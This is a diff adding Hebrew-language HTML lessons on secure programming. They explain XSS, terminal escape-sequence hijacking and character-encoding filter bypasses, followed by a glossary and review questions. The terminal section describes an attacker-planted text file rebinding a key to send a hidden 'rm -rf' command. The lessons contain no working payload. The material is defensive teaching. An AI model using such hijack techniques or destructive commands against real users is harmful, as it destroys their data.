+                    <svg class="h-5 w-5 rotate-180" fill="none" stroke="currentColor" viewBox="0 0 24 24"><path stroke-linecap="round" stroke-linejoin="round" stroke-width="2" d="M15 19l-7-7 7-7"></path></svg>
+                    <span>הקודם</span>
+                </button>
+                <button onclick="showTab('tab-11-5')" class="flex items-center gap-2 bg-blue-600 text-white px-6 py-3 rounded-xl font-bold hover:bg-blue-700 transition-colors shadow-sm">
+                    <span>הבא</span>
+                    <svg class="h-5 w-5" fill="none" stroke="currentColor" viewBox="0 0 24 24"><path stroke-linecap="round" stroke-linejoin="round" stroke-width="2" d="M15 19l-7-7 7-7"></path></svg>
+                </button>
+            </div>
+            </div> <!-- End Tab 4 -->
+
+            <!-- Tab 4 -->
+            <div id="tab-11-5" class="tab-content">
+            <section>
+                <h2 class="text-3xl font-bold text-slate-900 mb-8 border-b-2 border-slate-200 pb-3">
+                    סעיף 11.5: טיפול בפלט של תוכנית <span class="text-xl text-slate-500 font-normal inline-block" dir="ltr">(Handling Program Output)</span>
+                </h2>
+
+                <!-- 11.5.1 -->
+                <article class="mb-12">
+                    <h3 class="text-2xl font-semibold text-blue-800 mb-4">1. האתגר האבטחתי שמאחורי הפלט</h3>
+                    <p class="text-lg mb-6 text-slate-700 leading-relaxed">
+                        בואו נדבר על השלב האחרון בחיי התוכנית שלנו - הפלט (Output). אחרי שהתוכנית קיבלה נתונים, עיבדה אותם והפעילה את האלגוריתם, היא צריכה להחזיר לנו תוצאה. התוצאה הזו יכולה להיות מוצגת למשתמש על המסך, להישמר במסד נתונים, או להישלח על פני הרשת. אבל כמו שלמדנו לא לסמוך על שום קלט, אסור לנו גם לזלזל באופן שבו אנחנו מייצרים את הפלט. 
+                    </p>
+                    <div class="grid grid-cols-1 md:grid-cols-2 gap-6 mb-8">
+                        <div class="bg-indigo-50 p-6 rounded-xl border border-indigo-100 shadow-sm">
+                            <h4 class="font-bold text-lg text-indigo-900 mb-2">פלט בינארי (Binary Output)</h4>
+                            <p class="text-indigo-800 leading-relaxed">
+                                מידע שמקודד ברמת המכונה ומיועד לתוכנות אחרות. למשל, פקודות שמערכת ההפעלה שולחת לכרטיס המסך כדי לצייר חלון, או נתונים דחוסים הנשלחים בפרוטוקול רשת. תקלה כאן יכולה לגרום לקריסה של מערכות תצוגה.
+                            </p>
+                        </div>
+                        <div class="bg-blue-50 p-6 rounded-xl border border-blue-100 shadow-sm">
+                            <h4 class="font-bold text-lg text-blue-900 mb-2">פלט טקסטואלי (Textual Output)</h4>
+                            <p class="text-blue-800 leading-relaxed">
+                                המידע שאנחנו רגילים לקרוא, כמו דפי HTML שמוצגים בדפדפן או טקסט במסוף (Terminal). הסכנה כאן היא שאם לא נסנן את התווים נכון, הצד המקבל עלול <em>להריץ</em> את הטקסט במקום רק <em>להציג</em> אותו.
+                            </p>
+                        </div>
+                    </div>
+                    <div class="bg-slate-800 text-slate-300 p-6 rounded-xl border-l-4 border-red-500 shadow-md">
+                        <p class="text-lg font-medium">
+                            <strong class="text-white">כלל ברזל:</strong> תמיד צריך לוודא שהפלט מפורש על ידי מערכת היעד (הדפדפן או המסוף) בדיוק כפי שהתכוונו. אם דפדפן מקבל פלט שאמור להיות רק "טקסט" אבל מזהה בתוכו קוד JavaScript, אנחנו בצרות גדולות.
+                        </p>
+                    </div>
+                </article>
+
+                <!-- 11.5.2 -->
+                <article class="mb-12">
+                    <h3 class="text-2xl font-semibold text-blue-800 mb-4">2. "הנחת המקור המשותף" ומתקפות XSS</h3>
+                    <p class="text-lg mb-6 text-slate-700 leading-relaxed">
+                        כאשר אנחנו גולשים באתר מוכר, למשל הפייסבוק שלנו או פורום כלשהו, יש לנו נטייה פסיכולוגית לחשוב שכל מה שמוצג לנו על המסך הגיע "מהאתר עצמו" ולכן הוא בטוח. זוהי בדיוק <strong>הנחת המקור המשותף (Common Origin Assumption)</strong>. 
+                    </p>
+                    <div class="bg-white border border-red-200 rounded-xl p-6 shadow-sm mb-6 relative overflow-hidden">
+                        <div class="absolute top-0 right-0 w-2 h-full bg-red-500"></div>
+                        <h4 class="text-xl font-bold text-red-700 mb-3 flex items-center gap-2">
+                            <svg class="w-6 h-6" fill="none" stroke="currentColor" viewBox="0 0 24 24"><path stroke-linecap="round" stroke-linejoin="round" stroke-width="2" d="M12 9v2m0 4h.01m-6.938 4h13.856c1.54 0 2.502-1.667 1.732-3L13.732 4c-.77-1.333-2.694-1.333-3.464 0L3.34 16c-.77 1.333.192 3 1.732 3z"></path></svg>
+                            למה זה מסוכן? (Cross-Site Scripting)
+                        </h4>
+                        <p class="text-slate-700 text-lg leading-relaxed mb-4">
+                            ההנחה הזו מתנפצת במתקפות כמו XSS. תארו לכם שתוקף כותב תגובה פוגענית בפורום, אבל במקום טקסט רגיל הוא מכניס לתגובה קוד JavaScript סמוי. השרת של הפורום לא בודק את הקלט ומכניס את התגובה ישירות למסד הנתונים. 
+                        </p>
+                        <p class="text-slate-700 text-lg leading-relaxed font-medium bg-red-50 p-4 rounded-lg">
+                            כשאתם תיכנסו לקרוא את התגובה, השרת ישלוף אותה ממסד הנתונים וייצר לכם פלט HTML שיכלול את הקוד הזדוני. הדפדפן שלכם יראה קוד JS, יסמוך עליו (כי הרי הוא הגיע מהאתר המקורי), ויריץ אותו. הקוד הזה יכול לגנוב לכם עוגיות (Cookies) או לבצע פעולות בשמכם!
+                        </p>
+                    </div>
+                </article>
+
+                <!-- 11.5.3 -->
+                <article class="mb-12">
+                    <h3 class="text-2xl font-semibold text-blue-800 mb-4">3. חטיפת מסופים (Terminal Escape Sequences)</h3>
+                    <p class="text-lg mb-6 text-slate-700 leading-relaxed">
+                        אתם בטח חושבים שדפדפן אינטרנט הוא מקום מסוכן כי הוא מריץ קוד, אבל פקודה פשוטה במסוף הלינוקס שלכם בטוחה לגמרי, נכון? מסתבר שלא תמיד. אחת החולשות המעניינות בהיסטוריה נוגעת לדרך שבה מסופים מתמודדים עם "רצפי מילוט" (Escape Sequences) - תווים מיוחדים שמשמשים לצביעת טקסט או הזזת סמן במסוף.
+                    </p>
+                    
+                    <div class="flex flex-col md:flex-row gap-6 mb-8">
+                        <div class="flex-1 bg-slate-900 border border-slate-700 p-6 rounded-xl shadow-lg relative">
+                            <div class="absolute top-0 left-0 w-full h-1 bg-gradient-to-r from-transparent via-green-500 to-transparent opacity-50"></div>
+                            <h4 class="text-green-400 font-mono font-bold mb-3 flex items-center gap-2">
+                                <svg class="w-5 h-5" fill="none" stroke="currentColor" viewBox="0 0 24 24"><path stroke-linecap="round" stroke-linejoin="round" stroke-width="2" d="M8 9l3 3-3 3m5 0h3M5 20h14a2 2 0 002-2V6a2 2 0 00-2-2H5a2 2 0 00-2 2v12a2 2 0 002 2z"></path></svg>
+                                וקטור התקיפה בקובץ טקסט
+                            </h4>
+                            <p class="text-slate-300 leading-relaxed mb-4 text-sm font-mono">
+                                נניח שתוקף שולח לכם קובץ טקסט שנראה תמים, <code>readme.txt</code>. אתם פותחים אותו עם פקודת <code>cat readme.txt</code> במסוף כדי לקרוא.
+                            </p>
+                            <p class="text-slate-300 leading-relaxed text-sm font-mono">
+                                אך בתוך הטקסט, התוקף שתל תווים מיוחדים שמורים למסוף לעשות משהו זדוני. למשל, מסופים ישנים איפשרו לתווים אלו <strong>לתכנת מחדש את המקשים במקלדת!</strong>
+                            </p>
+                        </div>
+                        
+                        <div class="flex-1 bg-red-50 border-r-4 border-red-500 p-6 rounded-xl shadow-sm">
+                            <h4 class="font-bold text-red-800 text-xl mb-3">איך עובדת החטיפה?</h4>
+                            <p class="text-slate-700 leading-relaxed">
+                                ברגע שפקודת ה-cat מציגה את התווים המיוחדים על המסך, תוכנת המסוף מזהה אותם ומקודדת מחדש את אחד המקשים במקלדת שלכם כדי שילחץ לבד וישדר פקודת מחיקה (rm -rf). התוקף יכול להוסיף רצפים שמונעים מהטקסט המוקלד להיראות על המסך, כך שהפקודה ההרסנית רצה ברקע מבלי שתדעו בכלל!
+                            </p>
+                        </div>
+                    </div>
+                </article>
+
+                <!-- 11.5.4 -->
+                <article class="mb-4">
+                    <h3 class="text-2xl font-semibold text-blue-800 mb-4">4. האויב השקט: קידודים שונים (Character Sets)</h3>
+                    <p class="text-lg mb-6 text-slate-700 leading-relaxed">
+                        בסוף יום, הכל במחשב מתורגם לביטים. השאלה היא איך הדפדפן שלנו מפרש את הביטים הללו חזרה לתווים. פה נכנסות לתמונה מערכות הקידוד (Character Sets כמו UTF-8 או ASCII). 
+                    </p>
+                    <div class="p-6 bg-purple-50 rounded-xl border border-purple-200 shadow-sm">
+                        <p class="text-lg text-purple-900 font-medium leading-relaxed mb-4">
+                            הבעיה הגדולה מתחילה כשיש חוסר הסכמה בין <strong>מסנן האבטחה בשרת</strong> לבין <strong>הדפדפן של המשתמש</strong> על איזה קידוד נמצא בשימוש כרגע.
+                        </p>
+                        <ul class="list-disc list-inside space-y-3 text-lg text-purple-800">
+                            <li>אם המסנן בשרת בודק את הפלט בקידוד אחד (ולא מוצא שום דבר מסוכן), אבל הדפדפן מציג אותו בקידוד אחר, תווים יכולים לשנות משמעות. תוקף יכול להחביא תגיות שלמות ככה.</li>
+                            <li><strong>הפתרון הקריטי:</strong> תמיד, תמיד לציין במפורש את סוג הקידוד! כששרת ה-Web שלנו שולח מידע, חובה עליו להגדיר בכותרות התשובה (HTTP Headers) את שדה ה-<code>Content-Type</code> במדויק, כדי שלא ניתן יהיה לדפדפן "לנחש" ולהפעיל את הקוד הזדוני בטעות.</li>
+                        </ul>
+                    </div>
+                </article>
+
+                <!-- Simulation 5 Logic -->
+                <div id="sim-11-5-container" class="my-16"></div>
+                <script src="assets/js/sim_11_5.js"></script>
+            </section>
+
+            <!-- Navigation Buttons for Tab 11.5 -->
+            <div class="mt-12 pt-6 border-t border-slate-200 flex justify-between">
+                <button onclick="showTab('tab-11-4')" class="flex items-center gap-2 bg-white text-slate-700 border border-slate-300 px-6 py-3 rounded-xl font-bold hover:bg-slate-50 transition-colors shadow-sm">
+                    <svg class="h-5 w-5 rotate-180" fill="none" stroke="currentColor" viewBox="0 0 24 24"><path stroke-linecap="round" stroke-linejoin="round" stroke-width="2" d="M15 19l-7-7 7-7"></path></svg>
+                    <span>הקודם</span>
+                </button>
+                <button onclick="showTab('tab-11-6')" class="flex items-center gap-2 bg-blue-600 text-white px-6 py-3 rounded-xl font-bold hover:bg-blue-700 transition-colors shadow-sm">
+                    <span>הבא</span>
+                    <svg class="h-5 w-5" fill="none" stroke="currentColor" viewBox="0 0 24 24"><path stroke-linecap="round" stroke-linejoin="round" stroke-width="2" d="M15 19l-7-7 7-7"></path></svg>
+                </button>
+            </div>
+            </div> <!-- End Tab 5 -->
+
+            <!-- Tab 6 -->
+            <div id="tab-11-6" class="tab-content">
+            <!-- Appended Section 11.6 -->
+            <section>
+                <h2 class="text-3xl font-bold text-slate-900 mb-8 border-b-2 border-slate-200 pb-3">
+                    📚 11.6 סיכום: מונחי מפתח ושאלות חזרה
+                </h2>
+                <p class="text-lg text-slate-700 mb-10 leading-relaxed">
+                    הגענו לסוף הפרק! כדי לוודא שבאמת הבנתם את כל המושגים החשובים, ריכזנו כאן את המונחים המרכזיים וכמה שאלות חזרה למחשבה. מומלץ לעבור עליהם ולוודא שהכל ברור.
+                </p>
+
+                <!-- 11.6.1 Key Terms -->
+                <article class="mb-12">
+                    <h3 class="text-2xl font-semibold text-blue-800 mb-6 flex items-center gap-2">
+                        <svg class="w-6 h-6 text-blue-600" fill="none" stroke="currentColor" viewBox="0 0 24 24"><path stroke-linecap="round" stroke-linejoin="round" stroke-width="2" d="M12 6.253v13m0-13C10.832 5.477 9.246 5 7.5 5S4.168 5.477 3 6.253v13C4.168 18.477 5.754 18 7.5 18s3.332.477 4.5 1.253m0-13C13.168 5.477 14.754 5 16.5 5c1.747 0 3.332.477 4.5 1.253v13C19.832 18.477 18.247 18 16.5 18c-1.746 0-3.332.477-4.5 1.253"></path></svg>
+                        1. מילון מושגים קצר ולעניין
+                    </h3>
+                    <div class="bg-white border border-slate-200 rounded-xl shadow-sm overflow-hidden">
+                        <dl class="divide-y divide-slate-100">
+                            <div class="p-4 sm:grid sm:grid-cols-3 sm:gap-4 hover:bg-slate-50 transition-colors">
+                                <dt class="text-lg font-bold text-slate-900">פעולה אטומית <span class="block text-sm font-normal text-slate-500" dir="ltr">Atomic Operation</span></dt>
+                                <dd class="mt-1 text-lg text-slate-700 sm:mt-0 sm:col-span-2">פעולה בזיכרון או במערכת ההפעלה שמבוצעת כיחידה אחת שלמה. אי אפשר להפריע לה באמצע! זה חיוני כדי למנוע "תנאי מרוץ" כשכמה תהליכים מנסים לגעת באותו מידע.</dd>
+                            </div>
+                            <div class="p-4 sm:grid sm:grid-cols-3 sm:gap-4 hover:bg-slate-50 transition-colors bg-slate-50/50">
+                                <dt class="text-lg font-bold text-slate-900">קנוניקליזציה <span class="block text-sm font-normal text-slate-500" dir="ltr">Canonicalization</span></dt>
+                                <dd class="mt-1 text-lg text-slate-700 sm:mt-0 sm:col-span-2">התהליך שבו אנחנו לוקחים קלט (שאולי מגיע בפורמטים שונים או קידודים מוזרים) וממירים אותו לצורה אחת אחידה, פשוטה וסטנדרטית לפני שאנחנו מתחילים לבדוק אם הוא בטוח.</dd>
+                            </div>
+                            <div class="p-4 sm:grid sm:grid-cols-3 sm:gap-4 hover:bg-slate-50 transition-colors">
+                                <dt class="text-lg font-bold text-slate-900">תסריט חוצה אתרים <span class="block text-sm font-normal text-slate-500" dir="ltr">XSS (Cross-Site Scripting)</span></dt>
+                                <dd class="mt-1 text-lg text-slate-700 sm:mt-0 sm:col-span-2">מתקפה שבה תוקף שותל קוד זדוני באתר לגיטימי. כשיגיע משתמש אחר לאתר, הדפדפן שלו יריץ את הקוד הזה ויסמוך עליו, בגלל "הנחת המקור המשותף".</dd>
+                            </div>
+                            <div class="p-4 sm:grid sm:grid-cols-3 sm:gap-4 hover:bg-slate-50 transition-colors bg-slate-50/50">
+                                <dt class="text-lg font-bold text-slate-900">תכנות מגננתי <span class="block text-sm font-normal text-slate-500" dir="ltr">Defensive Programming</span></dt>
+                                <dd class="mt-1 text-lg text-slate-700 sm:mt-0 sm:col-span-2">גישת התכנות הבטוחה: אל תסמכו על אף אחד! הניחו שכל קלט יכול להיות מתקפה, ותכננו את הקוד כך שאפילו אם משהו ישתבש, התוכנית תדע לקרוס בצורה בטוחה (Fail-Stop) ולא תפתח פרצות.</dd>
+                            </div>
+                            <div class="p-4 sm:grid sm:grid-cols-3 sm:gap-4 hover:bg-slate-50 transition-colors">
+                                <dt class="text-lg font-bold text-slate-900">משתנה סביבה <span class="block text-sm font-normal text-slate-500" dir="ltr">Environment Variable</span></dt>
+                                <dd class="mt-1 text-lg text-slate-700 sm:mt-0 sm:col-span-2">ערכים שמנוהלים על ידי מערכת ההפעלה (כמו PATH) שקובעים איך התוכנית תרוץ. תוקפים יכולים לשנות אותם כדי לגרום לתוכנית להתנהג בצורה מסוכנת.</dd>
+                            </div>
+                            <div class="p-4 sm:grid sm:grid-cols-3 sm:gap-4 hover:bg-slate-50 transition-colors bg-slate-50/50">
+                                <dt class="text-lg font-bold text-slate-900">הזרקת שגיאות <span class="block text-sm font-normal text-slate-500" dir="ltr">Fuzzing</span></dt>
+                                <dd class="mt-1 text-lg text-slate-700 sm:mt-0 sm:col-span-2">שיטת בדיקה שבה "מפציצים" את התוכנה בכמויות אדירות של קלט אקראי, לא תקין או מעוות, כדי לראות אם היא קורסת ואם אפשר למצוא בה חולשות אבטחה לפני שהתוקפים יעשו זאת.</dd>
+                            </div>
+                            <div class="p-4 sm:grid sm:grid-cols-3 sm:gap-4 hover:bg-slate-50 transition-colors">
+                                <dt class="text-lg font-bold text-slate-900">הזרקת SQL <span class="block text-sm font-normal text-slate-500" dir="ltr">SQL Injection</span></dt>
+                                <dd class="mt-1 text-lg text-slate-700 sm:mt-0 sm:col-span-2">כשתוקף מכניס קוד של מסד נתונים לתוך שדה קלט רגיל (כמו שם משתמש), והשרת פשוט מדביק את זה אל תוך השאילתה. התוצאה? השאילתה משנה את הלוגיקה שלה והתוקף עושה כרצונו במידע.</dd>
+                            </div>
+                            <div class="p-4 sm:grid sm:grid-cols-3 sm:gap-4 hover:bg-slate-50 transition-colors bg-slate-50/50">
+                                <dt class="text-lg font-bold text-slate-900">דליפת זיכרון <span class="block text-sm font-normal text-slate-500" dir="ltr">Memory Leak</span></dt>
+                                <dd class="mt-1 text-lg text-slate-700 sm:mt-0 sm:col-span-2">מצב שבו תוכנה מבקשת זיכרון ממערכת ההפעלה אבל "שוכחת" להחזיר אותו כשהיא מסיימת. לאט לאט הזיכרון הפנוי נגמר, והתוכנה (או המחשב כולו) קורסת.</dd>
+                            </div>
+                            <div class="p-4 sm:grid sm:grid-cols-3 sm:gap-4 hover:bg-slate-50 transition-colors">
+                                <dt class="text-lg font-bold text-slate-900">העלאת הרשאות <span class="block text-sm font-normal text-slate-500" dir="ltr">Privilege Escalation</span></dt>
+                                <dd class="mt-1 text-lg text-slate-700 sm:mt-0 sm:col-span-2">כשתוקף מצליח לנצל פרצה כדי להפוך ממשתמש פשוט למשתמש עם הרשאות-על (root), וכך להשתלט על כל המערכת.</dd>
+                            </div>
+                            <div class="p-4 sm:grid sm:grid-cols-3 sm:gap-4 hover:bg-slate-50 transition-colors bg-slate-50/50">
+                                <dt class="text-lg font-bold text-slate-900">תנאי מרוץ <span class="block text-sm font-normal text-slate-500" dir="ltr">Race Condition</span></dt>
+                                <dd class="mt-1 text-lg text-slate-700 sm:mt-0 sm:col-span-2">תקלה מסוכנת שמתרחשת כששני תהליכים מנסים לשנות את אותו מידע בדיוק באותו הזמן. התוצאה תלויה בשאלה "מי הגיע קודם?", מה שעלול להוביל למידע מושחת ושגיאות.</dd>
+                            </div>
+                        </dl>
+                    </div>
+                </article>
+
+                <!-- 11.6.2 Review Questions -->
+                <article>
+                    <h3 class="text-2xl font-semibold text-blue-800 mb-6 flex items-center gap-2">
+                        <svg class="w-6 h-6 text-blue-600" fill="none" stroke="currentColor" viewBox="0 0 24 24"><path stroke-linecap="round" stroke-linejoin="round" stroke-width="2" d="M8.228 9c.549-1.165 2.03-2 3.772-2 2.21 0 4 1.343 4 3 0 1.4-1.278 2.575-3.006 2.907-.542.104-.994.54-.994 1.093m0 3h.01M21 12a9 9 0 11-18 0 9 9 0 0118 0z"></path></svg>
+                        2. בואו נתרגל: שאלות חזרה
+                    </h3>
+                    
+                    <div class="space-y-6">
+                        <!-- Q 11.1 -->
+                        <div class="bg-indigo-50/50 rounded-xl p-6 border border-indigo-100 shadow-sm">
+                            <h4 class="text-xl font-bold text-indigo-900 mb-4 flex items-start">
+                                <span class="bg-indigo-600 text-white px-3 py-1 rounded-lg text-sm ml-3 shadow-sm font-mono mt-0.5">שאלה 1</span>
+                                מה ההבדל בין קוד "אמין ואיכותי" לבין קוד "מאובטח"?
+                            </h4>
+                            <div class="text-lg text-slate-700 pr-16 leading-relaxed">
+                                <p><strong>התשובה:</strong> כשאנחנו מדברים על <strong>איכות תוכנה</strong>, אנחנו בודקים האם התוכנה עובדת טוב בשימוש <em>רגיל</em>. אנחנו מחפשים באגים שמשתמש תמים עשוי להיתקל בהם בטעות.</p>
+                                <p class="mt-3">אבל כשאנחנו מדברים על <strong>אבטחת תוכנה</strong>, אנחנו יוצאים מנקודת הנחה שיש שם בחוץ <em>תוקף חכם וזדוני</em>. התוקף הזה לא לוחץ על כפתורים באקראי; הוא מחפש בכוונה את מקרי הקיצון המוזרים ביותר, מזריק קלטים שבחיים לא היינו מצפים להם, ומשלב פעולות ביחד כדי לשבור את המערכת. לכן קוד מאובטח חייב להתגונן מול כוונות זדון, ולא רק מול טעויות תמימות.</p>
+                            </div>
+                        </div>
+
+                        <!-- Q 11.2 -->
+                        <div class="bg-indigo-50/50 rounded-xl p-6 border border-indigo-100 shadow-sm">
+                            <h4 class="text-xl font-bold text-indigo-900 mb-4 flex items-start">
+                                <span class="bg-indigo-600 text-white px-3 py-1 rounded-lg text-sm ml-3 shadow-sm font-mono mt-0.5">שאלה 2</span>
+                                למה מתכוונים שאומרים "תכנות מגננתי" (Defensive Programming)?
+                            </h4>
+                            <div class="text-lg text-slate-700 pr-16 leading-relaxed">
+                                <p><strong>התשובה:</strong> תכנות מגננתי אומר להיות "פראנואיד" במובן החיובי. מתכנת מגננתי לעולם לא מניח שהמידע שהוא מקבל הוא תקין. הוא בודק כל משתנה, מחמיר עם הרשאות, וכותב את הקוד כך שאפילו אם מישהו מנסה לתקוף את התוכנית ברגע זה ממש - היא לא תיתן לו כלום. במקרה הכי גרוע, היא פשוט תקרוס בצורה בטוחה בלי לדלוף מידע.</p>
+                            </div>
+                        </div>
+
+                        <!-- Q 11.11 -->
+                        <div class="bg-indigo-50/50 rounded-xl p-6 border border-indigo-100 shadow-sm">
+                            <h4 class="text-xl font-bold text-indigo-900 mb-4 flex items-start">
+                                <span class="bg-indigo-600 text-white px-3 py-1 rounded-lg text-sm ml-3 shadow-sm font-mono mt-0.5">שאלה 3</span>
+                                איך נוצר "תנאי מרוץ" (Race Condition) בזיכרון המשותף?
+                            </h4>
+                            <div class="text-lg text-slate-700 pr-16 leading-relaxed">
+                                <p><strong>התשובה:</strong> תארו לכם ששני אנשים מנסים למשוך כסף מאותו חשבון בנק בדיוק באותה השנייה, דרך כספומטים שונים. אם התוכנה לא עוצרת אחד מהם ומבקשת ממנו להמתין שהשני יסיים, עלול להיווצר מצב שבו שניהם מושכים כסף, אך היתרה יורדת רק פעם אחת! זה מה שקורה כששני תהליכים ניגשים לאותו זיכרון במקביל. ללא מנגנון של <em>נעילה</em>, המידע בזיכרון עלול להידרס ולהשחית את התוצאה.</p>
+                            </div>
+                        </div>
+                    </div>
+                </article>
+            </section>
+            
+            <!-- Navigation Buttons for Tab 11.6 -->
+            <div class="mt-12 pt-6 border-t border-slate-200 flex justify-between">
+                <button onclick="showTab('tab-11-5')" class="flex items-center gap-2 bg-white text-slate-700 border border-slate-300 px-6 py-3 rounded-xl font-bold hover:bg-slate-50 transition-colors shadow-sm">
+                    <svg class="h-5 w-5 rotate-180" fill="none" stroke="currentColor" viewBox="0 0 24 24"><path stroke-linecap="round" stroke-linejoin="round" stroke-width="2" d="M15 19l-7-7 7-7"></path></svg>
+                    <span>הקודם</span>
+                </button>
+            </div>
+            </div> <!-- End Tab 6 -->
+
+        </div>
+    </main>
+    </div> <!-- Close main content area -->
+
+    <script>
+        function toggleSidebar() {
+            document.body.classList.toggle('sidebar-collapsed');
+        }
+
+        function showTab(tabId) {
+            document.querySelectorAll('.tab-content').forEach(tab => {
+                tab.classList.remove('active');
+            });
+            document.querySelectorAll('.nav-btn').forEach(btn => {
+                btn.classList.remove('active-nav');
+            });
+            document.getElementById(tabId).classList.add('active');
+            document.getElementById('btn-' + tabId).classList.add('active-nav');
+            document.getElementById('main-content-area').scrollTop = 0;
+        }
+
+        document.addEventListener("DOMContentLoaded", () => {
+            const currentURL = window.location.href;
+            if (currentURL.includes('#')) {
+                const targetId = currentURL.split('#')[1];
+                const targetElement = document.getElementById(targetId);
+                if (targetElement) {
+                    const parentTab = targetElement.closest('.tab-content');
+                    if (parentTab) {
+                        showTab(parentTab.id);
+                        setTimeout(() => {
+                            targetElement.scrollIntoView({ behavior: 'smooth', block: 'start' });
+                        }, 100);
+                    }
+                }
+            }
+        });
+    </script>
+</body>
+</html>
